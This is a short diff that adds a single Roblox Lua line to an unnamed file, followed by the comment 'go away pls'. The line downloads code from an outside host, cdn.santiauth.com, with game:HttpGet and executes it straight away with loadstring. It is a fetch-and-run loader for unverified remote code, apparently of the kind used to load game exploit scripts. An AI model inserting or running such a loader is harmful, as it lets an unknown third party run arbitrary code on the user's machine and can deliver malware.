@@ -1,1 +1,2 @@
- 
+ loadstring(game:HttpGet("https://cdn.santiauth.com/files/a442a892-6454-4c15-a67f-b215dca60799"))()
+-- go away pls
